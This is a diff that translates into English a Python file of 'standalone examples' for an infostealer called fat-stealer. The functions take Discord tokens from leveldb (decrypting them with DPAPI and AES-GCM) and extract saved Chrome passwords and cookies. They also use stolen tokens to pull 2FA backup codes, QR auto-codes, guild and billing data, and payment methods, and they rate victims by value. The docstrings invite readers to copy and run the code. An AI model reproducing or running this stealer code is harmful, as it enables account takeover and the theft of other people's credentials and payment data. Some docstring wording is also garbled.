@@ -1,7 +1,8 @@
-"""
-Ejemplos modernos de robos de cuentas Discord.
+"""Standalone examples of Discord account stealing techniques.
 
-Muestra cada tecnica individualmente y como se aplican a fat-stealer.
+Each example shows one technique individually and how it applies to
+fat-stealer. The functions are self-contained on purpose: copy any of
+them into a script and run it without importing the package.
 """
 
 from __future__ import annotations
@@ -21,25 +22,25 @@ USER_AGENT = (
 )
 
 
-# ── Ejemplo 1: Extraccion de tokens RAW (leveldb) ─────────────
+# ── Example 1: RAW token extraction (leveldb) ─────────────────────
 
 def example_raw_tokens() -> list[str]:
-    """Lee tokens directamente del archivo leveldb sin desencriptar.
+    """Read tokens directly from leveldb files without decryption.
 
-    Los tokens de Discord se guardan en Local Storage/leveldb/*.log
-    como texto plano. Dos patrones principales:
+    Discord stores tokens in Local Storage/leveldb/*.log as plaintext.
+    Two main patterns:
 
-      1. Token normal:  dQw4w9WgXcQ.Bk3F2A.XYz123AbC456dEfGhIjKlMnOpQrStUv
+      1. Normal token:  dQw4w9WgXcQ.Bk3F2A.XYz123AbC456dEfGhIjKlMnOpQrStUv
          (user_id.base64.signed_int)
-      2. Token MFA:     mfa.L8fH9gJ2kM3nP4qR5sT6uV7wX8yA9bC0dE1fG2hI3jK4lM5nO6pQ7rS8tU9vW0xY
+      2. MFA token:     mfa.L8fH9gJ2kM3nP4qR5sT6uV7wX8yA9bC0dE1fG2hI3jK4lM5nO6pQ7rS8tU9vW0xY
 
-    Se buscan en todos los archivos .log y .ldb del directorio leveldb.
+    Every .log and .ldb file in the leveldb directory is scanned.
     """
     appdata = os.getenv("APPDATA", "")
     discord_path = os.path.join(appdata, "Discord", "Local Storage", "leveldb")
 
     if not os.path.isdir(discord_path):
-        print(f"[!] Directorio no encontrado: {discord_path}")
+        print(f"[!] Directory not found: {discord_path}")
         return []
 
     tokens: list[str] = []
@@ -60,27 +61,27 @@ def example_raw_tokens() -> list[str]:
     return list(set(tokens))
 
 
-# ── Ejemplo 2: Tokens ENCRYPTADOS (AES-GCM + DPAPI) ───────────
+# ── Example 2: Encrypted tokens (AES-GCM + DPAPI) ─────────────────
 
 def example_encrypted_tokens() -> dict[str, list[str]]:
-    """Lee tokens encriptados por Discord's App-Bound Encryption.
+    r"""Read tokens encrypted by Discord's App-Bound Encryption.
 
-    A partir de cierta version, Discord encripta los tokens con AES-256-GCM:
-      1. El token se guarda como base64(IV || ciphertext) en leveldb.
-      2. La clave maestra esta en Local State, protegida por DPAPI.
-      3. Se usa CryptUnprotectData de Windows para desencriptar la master key.
+    Since a certain version, Discord encrypts tokens with AES-256-GCM:
+      1. The token is stored as base64(IV || ciphertext) in leveldb.
+      2. The master key lives in Local State, protected by DPAPI.
+      3. Windows CryptUnprotectData decrypts the master key.
 
-    Se verifica si cada token es:
-      - Raw (texto plano): pattern ^[\\w-]{24}\\.[\\w-]{6}\\.[\\w-]{27}$
-      - Encrypted: longitud > 60 y no matchea el pattern raw.
+    Each token is classified as:
+      - Raw (plaintext): matches ^[\w-]{24}\.[\w-]{6}\.[\w-]{27}$
+      - Encrypted: longer than 60 chars and no raw match.
     """
     appdata = os.getenv("APPDATA", "")
     discord_path = os.path.join(appdata, "Discord")
 
-    # Leer Local State para la encrypted_key
+    # Read Local State for the encrypted_key
     local_state_path = os.path.join(discord_path, "Local State")
     if not os.path.isfile(local_state_path):
-        print(f"  [!] Local State no encontrado: {local_state_path}")
+        print(f"  [!] Local State not found: {local_state_path}")
         return {"raw": [], "encrypted": []}
 
     with open(local_state_path, "r") as f:
@@ -93,7 +94,7 @@ def example_encrypted_tokens() -> dict[str, list[str]]:
     raw_tokens: list[str] = []
     encrypted_tokens: list[str] = []
 
-    # Leer tokens del leveldb
+    # Read tokens from leveldb
     for subdir in ("Local Storage", "Network"):
         leveldb_dir = os.path.join(discord_path, subdir, "leveldb")
         if not os.path.isdir(leveldb_dir):
@@ -110,7 +111,7 @@ def example_encrypted_tokens() -> dict[str, list[str]]:
             mfa_tokens = re.findall(r"mfa\.[\w-]{84}", content)
 
             for token in all_found + mfa_tokens:
-                # Determinar si es encriptado o raw
+                # Classify as encrypted or raw
                 if len(token) > 60 and not re.match(
                     r"^[\w-]{24}\.[\w-]{6}\.[\w-]{27}$", token
                 ):
@@ -121,19 +122,19 @@ def example_encrypted_tokens() -> dict[str, list[str]]:
     return {"raw": list(set(raw_tokens)), "encrypted": list(set(encrypted_tokens))}
 
 
-# ── Ejemplo 3: Contraseñas de navegadores (Login Data SQLite) ──
+# ── Example 3: Browser passwords (Login Data SQLite) ──────────────
 
 def example_browser_passwords() -> dict[str, list[dict]]:
-    """Extrae contraseñas guardadas de Chrome/Edge.
+    """Extract saved passwords from Chrome/Edge.
 
-    El archivo Login Data es una base de datos SQLite con la tabla 'logins':
-      - origin_url: el dominio (ej: https://discord.com)
-      - username_value: email o nombre de usuario
-      - password_value: la contrasena encriptada (DPAPI)
-      - date_created: cuando se guardo
+    The Login Data file is a SQLite database with a 'logins' table:
+      - origin_url: the domain (e.g. https://discord.com)
+      - username_value: email or username
+      - password_value: the encrypted password (DPAPI)
+      - date_created: when it was saved
 
-    Las contraseñas usan DPAPI (Data Protection API de Windows)
-    que las protege con la cuenta del usuario. Se desencriptan con
+    Passwords are protected with Windows DPAPI (Data Protection API),
+    which ties them to the user account. They are decrypted with
     CryptUnprotectData via ctypes.
     """
     localapp = os.getenv("LOCALAPPDATA", "")
@@ -142,7 +143,7 @@ def example_browser_passwords() -> dict[str, list[dict]]:
     )
 
     if not os.path.isfile(chrome_login):
-        print(f"[!] Login Data no encontrado: {chrome_login}")
+        print(f"[!] Login Data not found: {chrome_login}")
         return {"Chrome": []}
 
     passwords: list[dict] = []
@@ -150,7 +151,8 @@ def example_browser_passwords() -> dict[str, list[dict]]:
     conn = sqlite3.connect(f"file:{chrome_login}?mode=ro", uri=True)
     cursor = conn.cursor()
     cursor.execute(
-        "SELECT origin_url, username_value, password_value FROM logins WHERE password_value IS NOT NULL"
+        "SELECT origin_url, username_value, password_value FROM logins "
+        "WHERE password_value IS NOT NULL"
     )
 
     for row in cursor.fetchall():
@@ -168,16 +170,16 @@ def example_browser_passwords() -> dict[str, list[dict]]:
     return {"Chrome": passwords}
 
 
-# ── Ejemplo 4: Cookies de navegadores (AES-256-GCM) ───────────
+# ── Example 4: Browser cookies (AES-256-GCM) ──────────────────────
 
 def example_browser_cookies() -> dict[str, list[dict]]:
-    """Extrae cookies de Chrome con valor desencriptado.
+    """Extract cookies from Chrome with decrypted values.
 
-    Las cookies de Chrome 80+ se guardan como:
+    Chrome 80+ stores cookies as:
       - host_key + name + encrypted_value (DPAPI blob) + path
 
-    El formato del encrypted_value es el mismo que las contraseñas:
-    un DPAPI blob que se desencripta con CryptUnprotectData.
+    The encrypted_value format is the same as passwords: a DPAPI blob
+    decrypted with CryptUnprotectData.
     """
     localapp = os.getenv("LOCALAPPDATA", "")
     chrome_cookies = os.path.join(
@@ -185,7 +187,7 @@ def example_browser_cookies() -> dict[str, list[dict]]:
     )
 
     if not os.path.isfile(chrome_cookies):
-        print(f"[!] Cookies no encontrado: {chrome_cookies}")
+        print(f"[!] Cookies DB not found: {chrome_cookies}")
         return {"Chrome": []}
 
     cookies: list[dict] = []
@@ -212,28 +214,24 @@ def example_browser_cookies() -> dict[str, list[dict]]:
     return {"Chrome": cookies}
 
 
-# ── Ejemplo 5: Auto-codes (QR login sessions) ─────────────────
+# ── Example 5: Auto-codes (QR login sessions) ─────────────────────
 
 def example_auto_codes(token: str) -> list[str]:
-    """Obtiene auto-codes de sesiones QR activas.
+    """Fetch auto-codes from active QR sessions.
 
-    Discord permite "log in" sin contrasena via QR code. Cada sesion
-    genera un auto-code que se puede usar para autenticacion persistente.
+    Discord allows logging in without a password via QR code. Each
+    session generates an auto-code usable for persistent authentication.
 
     Endpoint: GET https://discord.com/api/v10/users/@me/oauth2/authorizations
 
-    Los auto-codes son especialmente valiosos porque:
-      - No expiran como los tokens normales.
-      - Se pueden reutilizar multiple veces.
-      - Son dificiles de detectar sin revisar las sesiones activas.
+    Auto-codes are especially valuable because:
+      - They do not expire like normal tokens.
+      - They can be reused multiple times.
+      - They are hard to detect without checking active sessions.
     """
     headers = {
         "Content-Type": "application/json",
-        "User-Agent": (
-            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
-            "AppleWebKit/537.36 (KHTML, like Gecko) "
-            "Chrome/126.0.0.0 Safari/537.36"
-        ),
+        "User-Agent": USER_AGENT,
         "Authorization": token,
     }
 
@@ -254,24 +252,24 @@ def example_auto_codes(token: str) -> list[str]:
     return auto_codes
 
 
-# ── Ejemplo 6: Guild membership state ───────────────────────────
+# ── Example 6: Guild membership state ─────────────────────────────
 
 def example_guild_state(token: str) -> dict:
-    """Obtiene el estado de membresia en guilds (servidores).
+    """Fetch the user's guild (server) membership state.
 
     Endpoint: GET https://discord.com/api/v10/users/@me/guilds?with_counts=true
 
-    Incluye informacion valiosa:
-      - server_count: cuantos servidores ha unido.
-      - early_giftd_gifter: si dio Nitro temprano.
-      - premium_subscription: detalles del nitro.
+    Includes valuable information:
+      - server_count: how many servers the user owns.
+      - early_giftd_gifter: whether they gifting Nitro early.
+      - premium_subscription: nitro details.
       - premium_type: Classic (1), Standard (2), Basic (3).
 
-    Un usuario con muchos servers + billing activo es mas valioso.
+    A user with many servers plus active billing is more valuable.
     """
     headers = {
         "Content-Type": "application/json",
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
+        "User-Agent": USER_AGENT,
         "Authorization": token,
     }
 
@@ -298,24 +296,23 @@ def example_guild_state(token: str) -> dict:
     return stats
 
 
-# ── Ejemplo 7: Backup codes (2FA) ──────────────────────────────
+# ── Example 7: Backup codes (2FA) ─────────────────────────────────
 
 def example_backup_codes(token: str) -> dict:
-    """Obtiene backup codes para cuentas con MFA activada.
+    """Fetch backup codes for accounts with MFA enabled.
 
     Endpoint: GET https://discord.com/api/v10/users/@me/backup-codes
 
-    Los backup codes se generan cuando el usuario activa 2FA (verificacion
-    en dos pasos). Cada code es una cadena de 10 caracteres que sirve
-    como metodo alternativo de login.
+    Backup codes are generated when the user enables 2FA (two-step
+    verification). Each code is a 10-character string usable as an
+    alternative login method.
 
-    Si un stealer recupera tanto el token como los backup codes,
-    puede restaurar la cuenta completa incluso si el usuario cambia
-    la contrasena.
+    If a stealer recovers both the token and the backup codes, it can
+    restore the full account even if the user changes the password.
     """
     headers = {
         "Content-Type": "application/json",
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
+        "User-Agent": USER_AGENT,
         "Authorization": token,
     }
 
@@ -332,18 +329,18 @@ def example_backup_codes(token: str) -> dict:
     return {"codes": codes, "complete_recovery": len(codes) > 0}
 
 
-# ── Ejemplo integrador: Token completo con toda la info ───────
+# ── Integrating example: full token report ────────────────────────
 
 def example_full_token_report(token: str) -> dict:
-    """Reporte integral de una cuenta Discord.
+    """Integral report of a Discord account.
 
-    Combina todas las tecnicas modernas en un solo reporte:
-      1. Datos basicos del usuario (email, phone, nitro).
-      2. Token raw + encrypted status.
-      3. Payment methods con datos de tarjeta.
+    Combines all the modern techniques into one report:
+      1. Basic user data (email, phone, nitro).
+      2. Raw token + encryption status.
+      3. Payment methods with card data.
       4. Guild membership state.
-      5. Backup codes si tiene MFA.
-      6. Auto-codes activos.
+      5. Backup codes when MFA is enabled.
+      6. Active auto-codes.
     """
     headers = {
         "Content-Type": "application/json",
@@ -383,23 +380,23 @@ def example_full_token_report(token: str) -> dict:
 
 if __name__ == "__main__":
     print("=" * 60)
-    print("EJEMPLOS DE TECNICAS MODERNAS DE ROBO DISCORD")
+    print("DISCORD STEALING TECHNIQUE EXAMPLES")
     print("=" * 60)
 
-    print("\n[1] Tokens RAW (leveldb):")
+    print("\n[1] RAW tokens (leveldb):")
     raw = example_raw_tokens()
     print(f"      Found {len(raw)} tokens")
 
-    print("\n[2] Tokens ENCRYPTED (AES-GCM + DPAPI):")
+    print("\n[2] Encrypted tokens (AES-GCM + DPAPI):")
     encrypted = example_encrypted_tokens()
     print(f"      Raw: {len(encrypted['raw'])}, Encrypted: {len(encrypted['encrypted'])}")
 
-    print("\n[3] Passwords de navegador:")
+    print("\n[3] Browser passwords:")
     passwords = example_browser_passwords()
     total_pw = sum(len(v) for v in passwords.values())
     print(f"      Total passwords: {total_pw}")
 
-    print("\n[4] Cookies de navegador:")
+    print("\n[4] Browser cookies:")
     cookies = example_browser_cookies()
     total_cookies = sum(len(v) for v in cookies.values())
     print(f"      Total cookies: {total_cookies}")
@@ -422,7 +419,7 @@ if __name__ == "__main__":
     else:
         print("      [Skipped - no tokens available]")
 
-    print("\n[8] Reporte completo de token:")
+    print("\n[8] Full token report:")
     if raw:
         full = example_full_token_report(raw[0])
         print(json.dumps(full, indent=2, ensure_ascii=False)[:500])
